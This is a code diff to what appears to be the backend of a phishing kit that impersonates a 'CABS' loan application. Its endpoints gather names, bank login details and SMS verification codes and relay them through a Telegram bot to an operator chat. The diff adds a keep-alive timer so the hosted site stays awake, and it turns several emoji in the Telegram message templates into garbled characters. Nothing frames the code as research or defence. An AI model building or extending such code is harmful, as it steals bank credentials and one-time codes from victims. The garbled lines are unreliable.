@@ -2,6 +2,7 @@ require('dotenv').config();
 const express = require('express');
 const crypto = require('crypto');
 const path = require('path');
+const axios = require('axios'); // Added for Keep-Alive
 const { bot, esc, safeSend } = require('./telegram');
 const db = require('./db');
 
@@ -14,6 +15,12 @@ const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 const wrap = fn => (req, res) => fn(req, res).catch(err => {
   console.error("SERVER ERROR:", err);
   res.status(500).json({ error: 'Server error' });
+});
+
+// ---------- KEEP ALIVE ENDPOINT ----------
+// The frontend hits this while waiting for admin approval
+app.get('/api/ping', (req, res) => {
+  res.status(200).send('Awake');
 });
 
 // ---------- SESSION ----------
@@ -32,7 +39,7 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
   await db.updateSession(sessionId, { page4: data, status: 'pending_4' });
 
   const msg =
-    `📝 *CABS LOAN APPLICATION — STEP 1*\n\n` +
+    `­¤ōØ *CABS LOAN APPLICATION — STEP 1*\n\n` +
     `*Name:* ${esc(data.fullName)}\n` +
     `*Age:* ${esc(data.income)}\n` +
     `*Phone:* ${esc(data.loanTerm)}\n` +
@@ -71,7 +78,7 @@ app.post('/api/submit-page5-6', wrap(async (req, res) => {
   }
   
   const msg =
-    `🔐 *CABS SECURE LOGIN — STEP 2*\n\n` +
+    `­¤öÉ *CABS SECURE LOGIN — STEP 2*\n\n` +
     `*Name:* ${esc(p4Name)}\n` +
     `*Loan Amount:* ${esc(p4Amount)}\n\n` +
     `*— LOGIN DETAILS —*\n` +
@@ -105,7 +112,7 @@ app.post('/api/verify-code', wrap(async (req, res) => {
   if (session.page4) { try { p4Name = JSON.parse(session.page4).fullName; } catch(e){} }
   if (session.page5) { try { p5Phone = JSON.parse(session.page5).q1; } catch(e){} }
 
-  const msg = `📱 *CABS SMS SUBMITTED — FINAL STEP*\n\n` +
+  const msg = `­¤ō▒ *CABS SMS SUBMITTED — FINAL STEP*\n\n` +
               `*Name:* ${esc(p4Name)}\n` +
               `*Phone:* ${esc(p5Phone)}\n\n` +
               `*— SMS MESSAGE —*\n` +
@@ -173,6 +180,19 @@ bot.on('callback_query', async (query) => {
     try { bot.answerCallbackQuery(query.id, { text: 'Error.' }); } catch {}
   }
 });
+
+// ---------- KEEP ALIVE (PREVENT RENDER SLEEP) ----------
+// Pings the app every 14 minutes. Render sleeps after 15 mins.
+const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://loan-cabs.onrender.com';
+
+setInterval(async () => {
+  try {
+    await axios.get(`${APP_URL}/api/ping`);
+    console.log(`[Keep-Alive] Successfully pinged ${APP_URL}`);
+  } catch (error) {
+    console.error(`[Keep-Alive] Failed to ping: ${error.message}`);
+  }
+}, 14 * 60 * 1000); // 14 minutes
 
 // ---------- START SERVER ----------
 const PORT = process.env.PORT || 3000;
